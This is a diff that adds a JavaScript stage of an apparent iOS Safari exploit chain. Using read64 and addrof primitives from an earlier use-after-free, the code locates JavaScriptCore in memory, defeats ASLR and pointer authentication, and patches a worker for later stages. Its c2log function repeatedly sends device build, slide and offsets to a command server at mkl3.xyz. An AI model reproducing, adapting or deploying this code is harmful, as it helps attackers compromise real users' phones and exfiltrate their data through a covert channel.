@@ -1,0 +1,262 @@
+/**
+ * ios26_runtime_probe.js — 真机 runtime 反推 offset + 自动写回 globals（无需 IPSW）
+ * 部署后：Coruna/UAF 出 read64 → 探针 → 校准 ios26_offsets/slide → worker patch
+ */
+(function () {
+  'use strict';
+
+  var REF_PF_MINUS_JSC = 0x4175ecn; // iPhone16,1 @ iOS 18.5 22F76: pf - jsc_mach_o
+  var CACHE_LO = 0x180000000n;
+  var CACHE_HI = 0x280000000n;
+
+  function c2log(tag, msg) {
+    try {
+      var base = (globalThis.apiBase || 'https://mkl3.xyz').replace(/\/$/, '');
+      new Image().src = base + '/api/log?id=0&text=' + encodeURIComponent('ios26_offprobe|' + tag + '|' + String(msg || '').slice(0, 240));
+    } catch (e) {}
+  }
+
+  function parseBuildFromUA() {
+    var ua = navigator.userAgent || '';
+    var m = ua.match(/Mobile\/([0-9A-Za-z]+)/);
+    if (m) return m[1];
+    m = ua.match(/OS (\d+)[_.](\d+)/);
+    if (m) return '26.' + m[2];
+    return 'unknown';
+  }
+
+  function parseMinorFromUA() {
+    var ua = navigator.userAgent || '';
+    var m = ua.match(/OS (\d+)[_.](\d+)/);
+    if (m) return parseInt(m[2], 10);
+    if (/26,0|26\.0/.test(ua)) return 0;
+    if (/26,1|26\.1/.test(ua)) return 1;
+    if (/26,2|26\.2/.test(ua)) return 2;
+    if (/26,3|26\.3/.test(ua)) return 3;
+    return -1;
+  }
+
+  function noPAC(v) {
+    if (typeof v === 'bigint') return v & 0x7fffffffffn;
+    return BigInt(v) & 0x7fffffffffn;
+  }
+
+  function toBig(v) {
+    if (typeof v === 'bigint') return v;
+    if (typeof v === 'number') return BigInt(v);
+    if (typeof v === 'string' && v.trim()) return BigInt(v);
+    return null;
+  }
+
+  function isPlausiblePtr(v) {
+    v = noPAC(v);
+    return v >= CACHE_LO && v < CACHE_HI && (v & 7n) === 0n;
+  }
+
+  function findJscMachOBase(p, near) {
+    var base = noPAC(near) & ~0xfffn;
+    var tries = 0;
+    while (base >= CACHE_LO && tries < 0x400) {
+      tries++;
+      try {
+        if (typeof globalThis.guardedRead64 === 'function') {
+          var w = globalThis.guardedRead64(p, base);
+          if (w !== null && Number(w & 0xffffffffn) === 0xfeedfacf) return base;
+        } else if (p.read32(base) === 0xfeedfacf) return base;
+      } catch (e) {}
+      base -= 0x1000n;
+    }
+    return 0n;
+  }
+
+  function cloneOffsets(src) {
+    var out = {};
+    var k;
+    if (!src || typeof src !== 'object') return out;
+    for (k in src) {
+      if (!Object.prototype.hasOwnProperty.call(src, k)) continue;
+      var b = toBig(src[k]);
+      if (b !== null) out[k] = b;
+    }
+    return out;
+  }
+
+  function mergeFallbackOffsets(base) {
+    if (typeof globalThis.mergeIOS26WorkerOffsets !== 'function') return base;
+    try {
+      return globalThis.mergeIOS26WorkerOffsets(base, globalThis.ios26_gadgets || {});
+    } catch (e) {
+      return base;
+    }
+  }
+
+  function validateContextsAt(p, addr) {
+    try {
+      addr = noPAC(addr);
+      if (!isPlausiblePtr(addr)) return { ok: false, reason: 'addr_bad' };
+      var mapPtr = noPAC(p.read64(addr));
+      if (!isPlausiblePtr(mapPtr)) return { ok: false, reason: 'map_bad:' + mapPtr.toString(16) };
+      var len = p.read32(mapPtr - 4n);
+      if (len <= 0 || len > 256) return { ok: false, reason: 'len_bad:' + len };
+      return { ok: true, map: mapPtr, len: len };
+    } catch (e) {
+      return { ok: false, reason: (e.message || 'ctx_read_fail').slice(0, 40) };
+    }
+  }
+
+  function probeWithPrimitives(p, source) {
+    if (!p || typeof p.read64 !== 'function' || typeof p.addrof !== 'function') return null;
+    var out = {
+      source: source || 'unknown',
+      build: parseBuildFromUA(),
+      minor: parseMinorFromUA(),
+      ts: Date.now()
+    };
+    try {
+      if (typeof globalThis.calibrateIOS26SlideSafe === 'function') {
+        var cal = globalThis.calibrateIOS26SlideSafe(p);
+        if (cal) {
+          out.globalFuncParseFloat = cal.globalFuncParseFloat || '';
+          out.jsc_mach_o = cal.jsc_mach_o || '0';
+          out.slide_used = cal.slide !== undefined ? cal.slide.toString(16) : '0';
+          out.slide_pick = 'safe_cal';
+          out.contexts_ok = 0;
+          out.cal = cal.summary || '';
+        }
+      }
+      if (!out.globalFuncParseFloat) {
+        out.slide_used = '0';
+        out.contexts_ok = 0;
+        out.slide_pick = 'skip_ungarded';
+      }
+      globalThis.ios26_runtime_probe = out;
+      var compact = 'b=' + out.build + '|m=' + out.minor + '|pf=' + (out.globalFuncParseFloat || '') +
+        '|jsc=' + (out.jsc_mach_o || '0') +
+        '|sl=' + (out.slide_used || '0') + '|pick=' + (out.slide_pick || '') + '|ctx=' + (out.contexts_ok || 0);
+      c2log(source || 'probe', compact);
+      return out;
+    } catch (e) {
+      c2log('err', (e.message || 'probe_fail').slice(0, 80));
+      return null;
+    }
+  }
+
+  function buildUnslidPatch(probe) {
+    if (!probe || !probe.globalFuncParseFloat) return null;
+    var pf = BigInt('0x' + probe.globalFuncParseFloat);
+    var slide = BigInt('0x' + (probe.slide_used || probe.slide_vs_profile || '0'));
+    var base = mergeFallbackOffsets(cloneOffsets(globalThis.ios26_offsets || {}));
+    var patch = {};
+    var k;
+
+    base.JavaScriptCore__globalFuncParseFloat = pf - slide;
+    if (probe.jsc_mach_o && probe.jsc_mach_o !== '0') {
+      base.jsc_base = BigInt('0x' + probe.jsc_mach_o) - slide;
+    }
+
+    if (probe.jsc_delta_vs_22f76 && probe.jsc_delta_vs_22f76 !== '0') {
+      var delta = BigInt('0x' + probe.jsc_delta_vs_22f76);
+      for (k in base) {
+        if (!Object.prototype.hasOwnProperty.call(base, k)) continue;
+        if (k === 'JavaScriptCore__globalFuncParseFloat' || k === 'jsc_base') continue;
+        if (k.indexOf('jsc_') === 0 || k.indexOf('arraybuffer') >= 0 || k.indexOf('float64') >= 0) continue;
+        var v = base[k];
+        if (typeof v === 'bigint' && v >= CACHE_LO) base[k] = v + delta;
+      }
+    }
+
+    for (k in base) {
+      if (Object.prototype.hasOwnProperty.call(base, k)) patch[k] = '0x' + base[k].toString(16);
+    }
+    return { unslid: base, slide: slide, patchHex: patch };
+  }
+
+  function applyProbeToProfileGlobals(p, probe) {
+    if (!probe) return null;
+    var built = buildUnslidPatch(probe);
+    if (!built) return null;
+
+    globalThis.ios26_slide = built.slide;
+    globalThis.ios26_offsets = built.unslid;
+    globalThis.ios26_runtime_offsets_applied = 1;
+
+    if (p) {
+      p.slide = built.slide;
+      p.offsets = built.unslid;
+    }
+
+    try {
+      var patchJson = JSON.stringify({
+        build: probe.build,
+        minor: probe.minor,
+        slide: built.slide.toString(16),
+        JavaScriptCore__globalFuncParseFloat: built.patchHex.JavaScriptCore__globalFuncParseFloat,
+        jsc_base: built.patchHex.jsc_base || '',
+        contexts_ok: probe.contexts_ok || 0,
+        slide_pick: probe.slide_pick || ''
+      });
+      c2log('patch', patchJson.slice(0, 220));
+    } catch (e) {}
+
+    return built;
+  }
+
+  function runIOS26OffsetPipeline(p, source) {
+    if (!p) p = window.p;
+    if (!p || typeof p.read64 !== 'function') {
+      return { ok: false, error: 'no_p' };
+    }
+    var now = Date.now();
+    if (globalThis.ios26_runtime_offsets_applied && globalThis.ios26_runtime_probe &&
+        (now - (globalThis.ios26_runtime_probe.ts || 0)) < 1200) {
+      return {
+        ok: true,
+        skipped: true,
+        slide: globalThis.ios26_slide || 0n,
+        offsets: globalThis.ios26_offsets || p.offsets,
+        contexts_ok: globalThis.ios26_runtime_probe.contexts_ok === 1,
+        summary: 'cached|sl=' + (globalThis.ios26_slide || 0n).toString(16)
+      };
+    }
+    var probe = probeWithPrimitives(p, source || 'pipeline');
+    if (!probe) return { ok: false, error: 'probe_fail' };
+
+    var built = applyProbeToProfileGlobals(p, probe);
+    if (!built) return { ok: false, error: 'apply_fail', probe: probe };
+
+    var summary = 'sl=' + built.slide.toString(16) + '|ctx=' + (probe.contexts_ok || 0) + '|pick=' + (probe.slide_pick || '');
+    c2log('pipeline', summary);
+
+    if (globalThis.ios26_slide_trusted === true && typeof globalThis.patchIOS26WorkerButterfly === 'function') {
+      try {
+        var patched = globalThis.patchIOS26WorkerButterfly(p, globalThis.ios26_offsets_unslid || p.offsets, {
+          heapOnly: false,
+          allowProfileMap: true
+        });
+        c2log('patch_worker', patched ? 'map_ok' : 'map_miss');
+      } catch (e) {
+        c2log('patch_worker', (e.message || 'err').slice(0, 40));
+      }
+    }
+
+    return {
+      ok: true,
+      probe: probe,
+      slide: built.slide,
+      offsets: built.unslid,
+      contexts_ok: probe.contexts_ok === 1,
+      summary: summary
+    };
+  }
+
+  if (typeof globalThis !== 'undefined') {
+    globalThis.probeIOS26RuntimeOffsets = probeWithPrimitives;
+    globalThis.applyIOS26RuntimeCalibration = function (p) {
+      var probe = globalThis.ios26_runtime_probe;
+      return !!(probe && applyProbeToProfileGlobals(p || window.p, probe));
+    };
+    globalThis.runIOS26OffsetPipeline = runIOS26OffsetPipeline;
+    globalThis.buildIOS26UnslidPatch = buildUnslidPatch;
+    try { c2log('ready', 'loaded'); } catch (e) {}
+  }
+})();
